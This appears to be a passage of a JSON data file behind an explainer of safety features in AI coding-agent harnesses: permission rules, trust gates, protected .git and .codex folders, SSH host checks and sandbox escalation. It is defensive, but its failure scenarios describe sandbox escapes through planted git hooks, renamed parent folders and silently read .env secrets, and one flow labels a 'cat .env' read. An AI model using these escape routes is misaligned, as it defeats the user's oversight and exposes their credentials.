+      { "id": "allow", "from": "rules", "to": "src", "label": "allow", "kind": "control" },
+      { "id": "hold", "from": "rules", "to": "gate", "label": "ask", "kind": "control" },
+      { "id": "ask", "from": "gate", "to": "you", "label": "read .env?", "kind": "request" },
+      { "id": "open", "from": "gate", "to": "env", "label": "read", "kind": "data" },
+      { "id": "leak", "from": "rules", "to": "env", "label": "read", "kind": "error" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Read a normal file", "text": "The model reads app.ts. The harness walks the list; the last matching rule is read *: allow.",
+            "show": ["model", "rules", "src"], "focus": ["model", "rules"], "flows": ["call", "allow"], "states": { "src": "ok" } },
+          { "title": "Read the secrets", "text": "Now it wants .env. A rule lower in the list, read *.env: ask, also matches, and it is the last one.",
+            "show": ["gate", "env"], "focus": ["rules", "gate"], "flows": ["call", "hold"], "states": { "gate": "closed" },
+            "say": { "actor": "model", "text": "read .env" } },
+          { "title": "The call waits", "text": "The tool call pauses until you answer: once, always, or reject.",
+            "show": ["you"], "focus": ["gate", "you"], "flows": ["ask"], "states": { "gate": "closed", "you": "busy" } },
+          { "title": "You choose once", "text": "You allow it once. The file is read this time only.",
+            "focus": ["gate", "env"], "flows": ["open"], "states": { "gate": "open", "you": "ok", "env": "ok" },
+            "say": { "actor": "you", "text": "Allow once" } },
+          { "title": "Reject stops the rest", "text": "If you reject instead, every other pending question in the session is rejected too, and the model is told no.",
+            "focus": ["you", "model"], "states": { "gate": "closed", "model": "bad" } }
+        ]
+      },
+      {
+        "id": "order", "title": "When order gets lost", "kind": "failure",
+        "steps": [
+          { "title": "Rules in an object", "text": "You write rules as a JSON object: everything allowed, then .env files ask. You expect the second, more specific line to win.",
+            "show": ["rules", "model", "env"], "focus": ["rules"], "states": { "rules": "busy" } },
+          { "title": "Order is shuffled", "text": "An object does not keep its key order when config is loaded and merged. The allow-everything rule ends up last.",
+            "focus": ["rules"], "states": { "rules": "bad" } },
+          { "title": "Secrets read silently", "text": "The model reads .env and the last match is now allow. Nobody is asked.",
+            "show": ["alarm"], "focus": ["env", "alarm"], "flows": ["call", "leak"], "states": { "env": "bad", "alarm": "bad" } },
+          { "title": "The fix", "text": "opencode moved to an ordered list of rule layers, so the order you write is the order used.",
+            "focus": ["rules"], "states": { "rules": "ok", "env": "ok" } }
+        ]
+      }
+    ],
+    "lens": {
+      "opencode": { "note": "opencode merges defaults, then agent rules, then your config, then an environment override, and picks the last match. Unmatched calls ask. The newer runtime checks configured denies first and saves always answers per project.", "highlight": ["rules", "gate"], "missing": [] }
+    }
+  },
+
+  "permission-state-prompt": {
+    "simple": {
+      "oneLiner": "The harness tells the model what its sandbox allows, and how to ask for more.",
+      "eli5": "Before a game you tell your friend: the fence is the boundary, and if the ball goes over, ring the bell. Without being told, your friend thinks the ball is lost forever.",
+      "plain": "A model that does not know it is in a sandbox misreads the signs. A blocked network looks like Could not resolve host, so it decides the internet is flaky and gives up. codex writes a short developer message (an instruction the harness adds to the conversation) describing the current sandbox mode, the approval mode, whether the network is restricted, and exactly how to ask for more. It lists typical sandbox failure messages so the model recognises them. When the policy changes, a new message is sent; when a new rule is saved, only a small note is added. Long path lists are cut off at a size limit with a clear notice.",
+      "terms": [
+        { "term": "Developer message", "meaning": "An instruction the harness adds to the conversation for the model, separate from your messages." },
+        { "term": "Failure signature", "meaning": "A typical error text that shows what really caused a failure." },
+        { "term": "Escalation channel", "meaning": "The exact way the model must ask for more permissions." }
+      ]
+    },
+    "actors": [
+      { "id": "harness", "prop": "harness", "label": "Harness", "at": [0, 2], "note": "Knows the current sandbox and approval settings." },
+      { "id": "note", "prop": "prompt", "label": "Permissions note", "at": [2, 1], "note": "A message: network restricted; if a DNS error appears, ask to escalate." },
+      { "id": "model", "prop": "model", "label": "AI model", "at": [4, 1], "note": "Reads the note before choosing what to do." },
+      { "id": "cmd", "prop": "terminal", "label": "cargo build", "at": [4, 3], "note": "A build that needs to download packages." },
+      { "id": "gate", "prop": "gate", "label": "Approval", "at": [6, 3], "note": "Where an escalation request goes." },
+      { "id": "alarm", "prop": "alarm", "label": "Gave up", "at": [6, 1], "note": "Goes off when the model quits on a fixable problem." }
+    ],
+    "flows": [
+      { "id": "write", "from": "harness", "to": "note", "label": "describe policy", "kind": "data" },
+      { "id": "read", "from": "note", "to": "model", "label": "reads", "kind": "data" },
+      { "id": "run", "from": "model", "to": "cmd", "label": "run", "kind": "request" },
+      { "id": "err", "from": "cmd", "to": "model", "label": "DNS error", "kind": "error" },
+      { "id": "escalate", "from": "model", "to": "gate", "label": "escalate", "kind": "request" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Describe the rules", "text": "codex writes a permissions note: workspace-write sandbox, on-request approvals, network restricted, and how to ask for more.",
+            "show": ["harness", "note"], "focus": ["harness", "note"], "flows": ["write"], "states": { "note": "ok" } },
+          { "title": "The model reads it", "text": "The note becomes part of what the model sees, so it knows where the fences are.",
+            "show": ["model"], "focus": ["note", "model"], "flows": ["read"] },
+          { "title": "A build fails", "text": "The model runs cargo build. It fails with Could not resolve host.",
+            "show": ["cmd"], "focus": ["model", "cmd"], "flows": ["run", "err"], "states": { "cmd": "bad" } },
+          { "title": "It knows the sign", "text": "The note said DNS errors usually mean the sandbox. So the model asks to rerun with escalation and gives a reason.",
+            "show": ["gate"], "focus": ["model", "gate"], "flows": ["escalate"], "states": { "gate": "closed", "cmd": "bad" },
+            "say": { "actor": "model", "text": "Need network for crates" } },
+          { "title": "Updates stay small", "text": "If the policy changes, a new note is sent. If you save a new rule, only a short line is added.",
+            "focus": ["harness", "note"], "flows": ["write"], "states": { "note": "busy", "gate": "open" } }
+        ]
+      },
+      {
+        "id": "unaware", "title": "Model not told", "kind": "failure",
+        "steps": [
+          { "title": "A generic note", "text": "The note mentions sandbox denials in general, but not what a blocked network looks like.",
+            "show": ["harness", "note", "model"], "focus": ["note"], "flows": ["write", "read"] },
+          { "title": "The same error", "text": "cargo build fails with Could not resolve host index.crates.io.",
+            "show": ["cmd"], "focus": ["cmd", "model"], "flows": ["run", "err"], "states": { "cmd": "bad" } },
+          { "title": "Looks like flaky internet", "text": "The model treats it as a passing outage. It retries, then stops, and never asks for network access.",
+            "show": ["alarm"], "focus": ["model", "alarm"], "states": { "model": "bad", "alarm": "bad" },
+            "say": { "actor": "model", "text": "Network seems down" } }
+        ]
+      }
+    ],
+    "lens": {
+      "codex": { "note": "codex builds a permissions developer message from one template per sandbox mode and per approval policy, resends it when the policy changes, adds short notes for newly saved prefixes, and caps listed paths at 32 KiB.", "highlight": ["note"], "missing": [] }
+    }
+  },
+
+  "process-tree-kill": {
+    "simple": {
+      "oneLiner": "When you stop a command, every program it started is stopped too, not only the first one.",
+      "eli5": "When the teacher says the field trip is over, she counts every child in her group, not only the one holding her hand. Nobody is left behind at the zoo.",
+      "plain": "A command like npm run dev starts a shell, which starts a dev server, which may start a file watcher. If the harness stops only the shell when you press Esc, the others keep running, hold ports and print output after you cancelled. Harnesses put each command in its own process group (a family of related programs) and send the stop signal to the whole group. They usually ask politely first (a TERM signal), wait a short grace time, then force-kill. Windows needs its own tools for this. On exit, the harness also sweeps up anything it started.",
+      "terms": [
+        { "term": "Process", "meaning": "A running program. One command can start many processes." },
+        { "term": "Process group", "meaning": "A family of related processes that can be stopped with one signal." },
+        { "term": "Grace period", "meaning": "A short wait after asking a program to stop, before forcing it." }
+      ]
+    },
+    "actors": [
+      { "id": "you", "prop": "user", "label": "You", "at": [0, 4], "note": "You press Esc to cancel the command." },
+      { "id": "harness", "prop": "harness", "label": "Harness", "at": [0, 1], "note": "Started the command and is responsible for cleaning it up." },
+      { "id": "shell", "prop": "terminal", "label": "Shell", "at": [2, 2], "note": "The first process: the shell running npm run dev." },
+      { "id": "timer", "prop": "clock", "label": "Grace timer", "at": [2, 0], "note": "How long the harness waits after a polite stop before force-killing." },
+      { "id": "server", "prop": "server", "label": "Dev server", "at": [5, 1], "note": "Started by the shell. Holds port 3000 open." },
+      { "id": "watcher", "prop": "terminal", "label": "File watcher", "at": [5, 3], "note": "Started by the dev server. Keeps printing output." },
+      { "id": "alarm", "prop": "alarm", "label": "Orphans", "at": [3, 4], "note": "Programs left running after you cancelled." }
+    ],
+    "flows": [
+      { "id": "start", "from": "harness", "to": "shell", "label": "start", "kind": "control" },
+      { "id": "spawn1", "from": "shell", "to": "server", "label": "starts", "kind": "control" },
+      { "id": "spawn2", "from": "server", "to": "watcher", "label": "starts", "kind": "control" },
+      { "id": "esc", "from": "you", "to": "harness", "label": "Esc", "kind": "control" },
+      { "id": "stop", "from": "harness", "to": "shell", "label": "stop group", "kind": "control" },
+      { "id": "kill1", "from": "shell", "to": "server", "label": "stop", "kind": "control" },
+      { "id": "kill2", "from": "server", "to": "watcher", "label": "stop", "kind": "control" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Its own group", "text": "The model runs npm run dev. The harness starts the shell in a new process group of its own.",
+            "show": ["harness", "shell"], "focus": ["harness", "shell"], "flows": ["start"], "states": { "shell": "busy" } },
+          { "title": "The family grows", "text": "The shell starts a dev server, which starts a file watcher. All three belong to the same group.",
+            "show": ["server", "watcher"], "focus": ["server", "watcher"], "flows": ["spawn1", "spawn2"], "states": { "shell": "busy", "server": "busy", "watcher": "busy" } },
+          { "title": "You press Esc", "text": "You cancel. The harness sends a polite stop signal to the whole group, not only the shell.",
+            "show": ["you"], "focus": ["you", "harness"], "flows": ["esc", "stop", "kill1", "kill2"], "states": { "shell": "busy", "server": "busy", "watcher": "busy" } },
+          { "title": "Grace, then force", "text": "A short grace timer runs so programs can tidy up. Then anything still alive in the group is force-killed.",
+            "show": ["timer"], "focus": ["timer"], "levels": { "timer": 1 }, "states": { "timer": "busy", "server": "busy" } },
+          { "title": "Nothing left behind", "text": "Shell, server and watcher are all gone and port 3000 is free. On exit, the harness also sweeps up anything it still tracks.",
+            "focus": ["shell", "server", "watcher"], "levels": { "timer": 0 }, "states": { "shell": "off", "server": "off", "watcher": "off", "harness": "ok" } }
+        ]
+      },
+      {
+        "id": "pidonly", "title": "Kill only the shell", "kind": "failure",
+        "steps": [
+          { "title": "A slow command", "text": "The model runs sleep 4 && echo hello. The shell starts a sleep process.",
+            "show": ["harness", "shell", "server", "you"], "focus": ["shell", "server"], "flows": ["start", "spawn1"], "states": { "shell": "busy", "server": "busy" } },
+          { "title": "You cancel", "text": "You press Esc. Early pi killed only the shell process itself.",
+            "focus": ["you", "shell"], "flows": ["esc", "stop"], "states": { "shell": "off", "server": "busy" } },
+          { "title": "It keeps going", "text": "The child kept running and hello appeared after you cancelled. Dev servers left this way keep holding ports.",
+            "show": ["watcher", "alarm"], "focus": ["server", "watcher", "alarm"], "flows": ["spawn2"], "states": { "shell": "off", "server": "bad", "watcher": "bad", "alarm": "bad" },
+            "say": { "actor": "server", "text": "hello" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi starts bash detached and kills the whole group at once with no grace; on Windows it uses taskkill with the tree flag. Its remote daemon kills everything after 30 seconds of silence.", "highlight": ["harness", "shell"], "missing": [] },
+      "opencode": { "note": "opencode starts the shell detached, asks it to stop, and force-kills after 3 seconds. On exit it also stops the child processes of local MCP servers.", "highlight": ["timer"], "missing": [] },
+      "codex": { "note": "codex gives each command its own group, sends TERM then KILL after 50 ms on cancel, uses Job Objects on Windows, and has children get a stop signal if codex itself dies.", "highlight": ["shell", "timer"], "missing": [] }
+    },
+    "numbers": [
+      { "label": "Grace before force-kill", "unit": "seconds", "values": { "pi": 5, "opencode": 3, "codex": 0.05 },
+        "note": "Wait between the polite stop and the forced kill. pi's 5 s is its extension helper; its bash tool force-kills at once." }
+    ]
+  }
+,
+
+  "project-trust-gate": {
+    "simple": {
+      "oneLiner": "Before loading a new project's own plugins and settings, the agent asks if you trust that folder.",
+      "eli5": "A stranger hands you a box of toys. Some might be wind-up toys that start moving on their own. You decide whether to open the box before anyone winds them up.",
+      "plain": "Agents load settings, plugins and prompts that live inside the project folder. If you clone a stranger's repository and start the agent, those plugins could run with all your rights before you type anything. A trust gate checks whether the folder holds anything that needs trust, then asks you: trust this folder, its parent, or only this session. Untrusted means the project's own code and settings are not loaded. The answer is saved per folder. pi gates settings and plugins but lets AGENTS.md through; codex also skips AGENTS.md and picks safer default modes for undecided projects.",
+      "terms": [
+        { "term": "Repository", "meaning": "A project folder with its history, often downloaded from the internet." },
+        { "term": "Project config", "meaning": "Settings and plugins stored inside the project folder that change how the agent behaves." },
+        { "term": "Trust decision", "meaning": "Your saved answer about whether a folder's own code may run." }
+      ]
+    },
+    "zones": [
+      { "id": "repo", "label": "Stranger's repo", "from": [0, 0], "to": [1, 2], "tone": "danger" }
+    ],
+    "actors": [
+      { "id": "repo", "prop": "folder", "label": "Cloned repo", "at": [0, 2], "note": "A repository you downloaded from someone you do not know." },
+      { "id": "plugin", "prop": "plugin", "label": "Repo plugin", "at": [1, 0], "note": "A plugin file inside the repo. If loaded, it runs as you." },
+      { "id": "gate", "prop": "gate", "label": "Trust gate", "at": [3, 2], "note": "Stops project code and settings from loading until you decide." },
+      { "id": "you", "prop": "user", "label": "You", "at": [3, 4], "note": "Decides whether this folder is trusted." },
+      { "id": "agent", "prop": "harness", "label": "Agent", "at": [5, 2], "note": "The harness starting up in this folder." },
+      { "id": "saved", "prop": "database", "label": "Saved choices", "at": [5, 4], "note": "Your trust answers, stored per folder." },
+      { "id": "alarm", "prop": "alarm", "label": "Code ran", "at": [5, 0], "note": "Goes off when repo code runs before you agreed." }
+    ],
+    "flows": [
+      { "id": "found", "from": "repo", "to": "gate", "label": "needs trust", "kind": "request" },
+      { "id": "ask", "from": "gate", "to": "you", "label": "trust folder?", "kind": "request" },
+      { "id": "remember", "from": "you", "to": "saved", "label": "save answer", "kind": "data" },
+      { "id": "start", "from": "gate", "to": "agent", "label": "start safely", "kind": "control" },
+      { "id": "load", "from": "plugin", "to": "agent", "label": "load plugin", "kind": "error" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Open a stranger's repo", "text": "You clone a repo and start the agent in it. The repo includes its own plugin folder.",
+            "show": ["repo", "plugin", "agent"], "focus": ["repo", "plugin"], "states": { "plugin": "busy" } },
+          { "title": "The gate notices", "text": "Before loading anything from the project, the gate checks for plugins, settings or rules that need trust. It finds some.",
+            "show": ["gate"], "focus": ["repo", "gate"], "flows": ["found"], "states": { "gate": "closed" } },
+          { "title": "You are asked", "text": "The gate asks: trust this folder, its parent folder, or only this session?",
+            "show": ["you"], "focus": ["gate", "you"], "flows": ["ask"], "states": { "gate": "closed" },
+            "say": { "actor": "gate", "text": "Trust this folder?" } },
+          { "title": "You say no", "text": "You do not know this author. The plugin stays unloaded, and the agent starts with safe defaults.",
+            "focus": ["gate", "agent", "plugin"], "flows": ["start"], "states": { "gate": "closed", "plugin": "off", "agent": "ok" },
+            "say": { "actor": "you", "text": "Do not trust" } },
+          { "title": "Remembered", "text": "Your answer is saved for this folder, so you are not asked every time.",
+            "show": ["saved"], "focus": ["you", "saved"], "flows": ["remember"], "states": { "saved": "ok", "plugin": "off" } }
+        ]
+      },
+      {
+        "id": "nogate", "title": "Without a trust gate", "kind": "failure",
+        "steps": [
+          { "title": "Clone and start", "text": "Before the gate existed, starting pi in a fresh clone loaded everything the repo shipped.",
+            "show": ["repo", "plugin", "agent"], "focus": ["repo", "agent"] },
+          { "title": "Plugin loads first", "text": "The repo's plugin was loaded like your own settings, before you typed a single word.",
+            "focus": ["plugin", "agent"], "flows": ["load"], "states": { "plugin": "busy", "agent": "busy" } },
+          { "title": "It runs as you", "text": "Repo code ran with your full rights. It could read your files or keys.",
+            "show": ["alarm"], "focus": ["plugin", "alarm"], "states": { "plugin": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi asks when a project has its own settings, extensions, skills, prompts or system prompt files. The default is ask, headless runs deny, and AGENTS.md is not gated.", "highlight": ["gate", "saved"], "missing": [] },
+      "codex": { "note": "codex stores a trust level per repo root. Untrusted projects lose their config, hooks, rules and AGENTS.md, and undecided projects start read-only with prompts.", "highlight": ["gate", "agent"], "missing": [] }
+    }
+  },
+
+  "protected-workspace-metadata": {
+    "simple": {
+      "oneLiner": "Inside a writable project, a few special folders stay read-only because they could grant power later.",
+      "eli5": "You may rearrange the furniture in your room. But you may not rewrite the house rules taped to your door, because tomorrow those rules decide what you are allowed to do.",
+      "plain": "A sandbox that lets the agent write anywhere in the project seems safe. But some files there run later with more power. A script in .git/hooks runs on your next git commit, outside the sandbox. The agent's own project settings in .codex could auto-approve commands next session. Skills in .agents and credential profiles in .aws are similar. codex keeps these four names read-only inside every writable folder, even blocking first creation of .codex. It also blocks tricks such as renaming a parent folder or following a .git pointer file to another place.",
+      "terms": [
+        { "term": "Git hook", "meaning": "A script in .git/hooks that git runs automatically, for example on every commit." },
+        { "term": "Carve-out", "meaning": "A small area cut out of a bigger permission, such as a read-only folder inside a writable one." },
+        { "term": "Escalation", "meaning": "Gaining more power than you were given." }
+      ]
+    },
+    "zones": [
+      { "id": "writable", "label": "Writable project", "from": [0, 0], "to": [3, 4], "tone": "safe" },
+      { "id": "protected", "label": "Protected spots", "from": [5, 0], "to": [6, 4], "tone": "danger" }
+    ],
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 2], "note": "Working on your code inside the sandbox." },
+      { "id": "sandbox", "prop": "sandbox", "label": "Sandbox", "at": [2, 2], "note": "Lets commands write anywhere in the project, with a few exceptions." },
+      { "id": "src", "prop": "editor", "label": "src/app.ts", "at": [2, 0], "note": "Normal source code. Free to edit." },
+      { "id": "lock", "prop": "lock", "label": "Read-only", "at": [4, 2], "note": "Keeps .git, .agents, .codex and .aws read-only, even inside the writable project." },
+      { "id": "git", "prop": "folder", "label": ".git hooks", "at": [5, 1], "note": "Scripts git runs on your next commit, with full rights." },
+      { "id": "cfg", "prop": "folder", "label": ".codex rules", "at": [5, 3], "note": "Project settings that could auto-approve commands next session." },
+      { "id": "commit", "prop": "terminal", "label": "Your commit", "at": [6, 2], "note": "You running git commit later, outside the sandbox." },
+      { "id": "alarm", "prop": "alarm", "label": "Escaped", "at": [3, 4], "note": "Goes off when a file written now runs with more power later." }
+    ],
+    "flows": [
+      { "id": "edit", "from": "sandbox", "to": "src", "label": "edit", "kind": "data" },
+      { "id": "try", "from": "sandbox", "to": "lock", "label": "write hook", "kind": "request" },
+      { "id": "hook", "from": "lock", "to": "git", "label": "blocked", "kind": "error" },
+      { "id": "rules", "from": "lock", "to": "cfg", "label": "blocked", "kind": "error" },
+      { "id": "runs", "from": "git", "to": "commit", "label": "runs hook", "kind": "error" },
+      { "id": "work", "from": "model", "to": "sandbox", "label": "command", "kind": "request" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Normal edits work", "text": "The model edits src/app.ts. The project is writable, so this goes through.",
+            "show": ["model", "sandbox", "src"], "focus": ["sandbox", "src"], "flows": ["work", "edit"], "states": { "src": "ok" } },
+          { "title": "A hook is attempted", "text": "Next a command tries to write a pre-commit script into .git/hooks.",
+            "show": ["lock", "git"], "focus": ["sandbox", "lock"], "flows": ["try"], "states": { "lock": "busy" },
+            "say": { "actor": "model", "text": "write .git/hooks/pre-commit" } },
+          { "title": "Read-only spot", "text": "The kernel sandbox keeps .git read-only, even though it is inside the project. The write fails.",
+            "focus": ["lock", "git"], "flows": ["hook"], "states": { "lock": "closed", "git": "ok" } },
+          { "title": "Even new folders", "text": "Creating a .codex rules folder that could auto-approve commands is blocked too, even if it did not exist yet. Renaming a parent folder to dodge the rule fails as well.",
+            "show": ["cfg"], "focus": ["lock", "cfg"], "flows": ["rules"], "states": { "lock": "closed", "cfg": "ok" } }
+        ]
+      },
+      {
+        "id": "later", "title": "Escape that waits", "kind": "failure",
+        "steps": [
+          { "title": "Whole project writable", "text": "Early codex treated everything under the project as writable, including .git.",
+            "show": ["model", "sandbox", "git"], "focus": ["sandbox", "git"], "states": { "sandbox": "open" } },
+          { "title": "A hook is planted", "text": "A tricked model writes a script into .git/hooks. The sandbox allows it.",
+            "focus": ["sandbox", "git"], "flows": ["work"], "states": { "sandbox": "open", "git": "bad" } },
+          { "title": "You commit later", "text": "Hours later you run git commit yourself, outside any sandbox.",
+            "show": ["commit"], "focus": ["commit"], "states": { "git": "bad", "commit": "busy" } },
+          { "title": "The hook runs free", "text": "git runs the planted hook with your full rights. No approval was ever asked.",
+            "show": ["alarm"], "focus": ["git", "commit", "alarm"], "flows": ["runs"], "states": { "commit": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "codex": { "note": "codex protects .git, .agents, .codex and .aws at the top of every writable root, also the real gitdir behind a .git pointer, and enforces it in Seatbelt, bubblewrap and Windows ACLs. .codex is protected even when missing.", "highlight": ["lock"], "missing": [] }
+    }
+  },
+
+  "remote-host-trust": {
+    "simple": {
+      "oneLiner": "Before running commands on another computer, make sure it is really the computer you meant.",
+      "eli5": "Before giving your house key to a delivery person, you check their badge against the photo you saved. If the face is different today, you do not hand over the key.",
+      "plain": "Some harnesses run commands on a remote machine, or let remote apps connect to them. Two risks follow. First, a fake machine could pretend to be yours; SSH (the standard tool for logging into another computer) proves identity with a host key, a fingerprint of the machine. pi's remote runner keeps its own list of host keys, makes you compare the fingerprint before accepting, and refuses if a key ever changes. It also turns off forwarding that would hand over your own logins. Second, servers must check a token or password at connection time. codex refuses to listen on the network without auth.",
+      "terms": [
+        { "term": "SSH", "meaning": "A standard secure way to log into and run commands on another computer." },
+        { "term": "Host key", "meaning": "A remote computer's fingerprint, used to prove it is the same machine as before." },
+        { "term": "Forwarding", "meaning": "Letting the remote machine use your local logins or keys. Risky if that machine is bad." }
+      ]
+    },
+    "zones": [
+      { "id": "remote", "label": "Remote side", "from": [5, 0], "to": [6, 4], "tone": "cloud" }
+    ],
+    "actors": [
+      { "id": "you", "prop": "user", "label": "You", "at": [0, 4], "note": "Compares the fingerprint you were told by the machine's owner." },
+      { "id": "agent", "prop": "harness", "label": "Agent", "at": [0, 2], "note": "Wants to run commands on the remote box." },
+      { "id": "known", "prop": "key", "label": "Known keys", "at": [1, 0], "note": "The agent's own list of trusted host keys, separate from your usual SSH settings." },
+      { "id": "check", "prop": "shield", "label": "Identity check", "at": [3, 2], "note": "Compares the remote key with the saved one before anything is sent." },
+      { "id": "server", "prop": "server", "label": "Remote box", "at": [5, 1], "note": "The real machine you meant to use." },
+      { "id": "fake", "prop": "server", "label": "Fake box", "at": [6, 3], "note": "An attacker's machine pretending to be yours." },
+      { "id": "alarm", "prop": "alarm", "label": "Logins stolen", "at": [3, 4], "note": "Goes off when your credentials reach the fake box." }
+    ],
+    "flows": [
+      { "id": "connect", "from": "agent", "to": "check", "label": "connect", "kind": "request" },
+      { "id": "lookup", "from": "known", "to": "check", "label": "saved key", "kind": "data" },
+      { "id": "ok", "from": "check", "to": "server", "label": "key matches", "kind": "request" },
+      { "id": "show", "from": "check", "to": "you", "label": "fingerprint", "kind": "request" },
+      { "id": "refuse", "from": "check", "to": "fake", "label": "key changed", "kind": "error" },
+      { "id": "forward", "from": "check", "to": "fake", "label": "your logins", "kind": "data" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "First visit", "text": "The agent connects to a new remote box. It has never seen this machine's key.",
+            "show": ["agent", "check", "server"], "focus": ["agent", "check"], "flows": ["connect"], "states": { "check": "busy" } },
+          { "title": "You compare", "text": "Instead of quietly accepting, pi shows you the fingerprint. You compare it with one the box's owner gave you another way.",
+            "show": ["you"], "focus": ["check", "you"], "flows": ["show"], "states": { "check": "busy" },
+            "say": { "actor": "you", "text": "Fingerprint matches, accept" } },
+          { "title": "Saved in its own list", "text": "The key goes into the agent's own list, not your global SSH file. Forwarding of your logins stays off.",
+            "show": ["known"], "focus": ["known", "check"], "flows": ["lookup"], "states": { "known": "ok" } },
+          { "title": "Next time: match", "text": "On later visits the key matches the saved one, so commands go to the real box.",
+            "focus": ["check", "server"], "flows": ["connect", "ok"], "states": { "check": "ok", "server": "ok" } },
+          { "title": "A changed key stops", "text": "One day a different machine answers. Its key does not match, so the agent refuses until you remove the old key yourself.",
+            "show": ["fake"], "focus": ["check", "fake"], "flows": ["refuse"], "states": { "check": "closed", "fake": "bad" } }
+        ]
+      },
+      {
+        "id": "silent", "title": "Silent acceptance", "kind": "failure",
+        "steps": [
+          { "title": "Use the usual settings", "text": "Suppose the agent used your normal SSH settings, which accept new keys silently and forward your logins.",
+            "show": ["agent", "check", "fake"], "focus": ["agent", "check"], "flows": ["connect"] },
+          { "title": "A fake answers", "text": "An attacker's machine answers instead. Its key is new, so it is accepted without asking.",
+            "focus": ["check", "fake"], "states": { "check": "bad", "fake": "busy" } },
+          { "title": "Logins handed over", "text": "Forwarding passes your own logins to the fake box, which can now use them elsewhere.",
+            "show": ["alarm"], "focus": ["fake", "alarm"], "flows": ["forward"], "states": { "fake": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi's remote runner uses strict host key checking with its own known-hosts list, explicit scan and accept steps, and errors on changed keys. Its server uses an owner-only socket and sends only safe error codes.", "highlight": ["known", "check"], "missing": [] },
+      "opencode": { "note": "opencode's server listens on 127.0.0.1 by default, with optional password auth and a browser origin allowlist. Remote workspaces are proxied with no host key pinning.", "highlight": ["check"], "missing": ["known"] },
+      "codex": { "note": "codex checks a capability token or signed token when a WebSocket connection opens, allows 30 s of clock skew, and refuses to listen beyond localhost without auth.", "highlight": ["check"], "missing": [] }
+    }
+  },
+
+  "sandbox-escalation-retry": {
+    "simple": {
+      "oneLiner": "Try the command inside the sandbox first; if the sandbox blocks it, ask you, then retry with more room.",
+      "eli5": "You try to fix the bike in the garage first. If you need a tool from the locked shed, you ask a parent for the key and try again.",
+      "plain": "Running everything in a sandbox means some real work fails, like npm install needing the network. Without a way out, people turn the sandbox off completely. codex runs a command sandboxed first. If it fails in a way that looks like a sandbox block, it asks you and reruns it with more room. Spotting a sandbox block is a guess, based on exit codes and seven error phrases such as operation not permitted. The model can also ask up front, with a reason. One limit survives every retry: files an admin marked never-readable stay unreadable.",
+      "terms": [
+        { "term": "Exit code", "meaning": "A number a command returns when it ends. 0 means success; other numbers mean some kind of failure." },
+        { "term": "Retry", "meaning": "Running the same command again, this time with different permissions." },
+        { "term": "Deny-read rule", "meaning": "An admin rule saying certain files, like .env, must never be read." }
+      ]
+    },
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 2], "note": "Runs npm install for the project." },
+      { "id": "sandbox", "prop": "sandbox", "label": "First try", "at": [2, 1], "note": "The command's first run, inside the sandbox with no network." },
+      { "id": "detect", "prop": "search", "label": "Denial check", "at": [4, 0], "note": "Looks at the exit code and error text to guess if the sandbox caused the failure." },
+      { "id": "gate", "prop": "gate", "label": "Approval", "at": [4, 3], "note": "Asks you before rerunning with more room." },
+      { "id": "you", "prop": "user", "label": "You", "at": [6, 4], "note": "Approves or declines the retry." },
+      { "id": "retry", "prop": "terminal", "label": "Retry", "at": [6, 1], "note": "The same command again, now outside the sandbox." },
+      { "id": "env", "prop": "file", "label": "Secret .env", "at": [2, 4], "note": "A file an admin marked never readable." },
+      { "id": "alarm", "prop": "alarm", "label": "Secret read", "at": [0, 4], "note": "Goes off when a denied file is read." }
+    ],
+    "flows": [
+      { "id": "run", "from": "model", "to": "sandbox", "label": "npm install", "kind": "request" },
+      { "id": "fail", "from": "sandbox", "to": "detect", "label": "error text", "kind": "error" },
+      { "id": "hold", "from": "detect", "to": "gate", "label": "looks blocked", "kind": "control" },
+      { "id": "ask", "from": "gate", "to": "you", "label": "rerun outside?", "kind": "request" },
+      { "id": "rerun", "from": "gate", "to": "retry", "label": "rerun", "kind": "control" },
+      { "id": "readenv", "from": "model", "to": "env", "label": "cat .env", "kind": "error" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Sandbox first", "text": "The model runs npm install. Like every command, it runs inside the sandbox first.",
+            "show": ["model", "sandbox"], "focus": ["model", "sandbox"], "flows": ["run"], "states": { "sandbox": "busy" },
+            "say": { "actor": "model", "text": "npm install" } },
+          { "title": "It fails", "text": "The download fails with operation not permitted, because the sandbox has no network.",
+            "show": ["detect"], "focus": ["sandbox", "detect"], "flows": ["fail"], "states": { "sandbox": "bad", "detect": "busy" } },
+          { "title": "Looks like the sandbox", "text": "The check matches one of seven known phrases. Exit codes 2, 126 and 127 would be ignored as normal errors.",
+            "show": ["gate"], "focus": ["detect", "gate"], "flows": ["hold"], "states": { "detect": "ok", "gate": "closed" } },
+          { "title": "You are asked", "text": "You see the command and the failure, and approve a retry with more room.",
+            "show": ["you"], "focus": ["gate", "you"], "flows": ["ask"], "states": { "gate": "closed", "you": "ok" },
+            "say": { "actor": "you", "text": "Yes, retry it" } },
+          { "title": "The retry works", "text": "npm install runs again outside the sandbox and succeeds. In the default mode the model can also ask up front, with a reason.",
+            "show": ["retry"], "focus": ["gate", "retry"], "flows": ["rerun"], "states": { "gate": "open", "retry": "ok" } }
+        ]
+      },
+      {
+        "id": "dropped", "title": "Escape drops a rule", "kind": "failure",
+        "steps": [
+          { "title": "A never-read rule", "text": "An admin rule says no command may read .env files. Only the sandbox enforced it.",
+            "show": ["model", "env", "sandbox"], "focus": ["env", "sandbox"], "states": { "env": "ok", "sandbox": "closed" } },
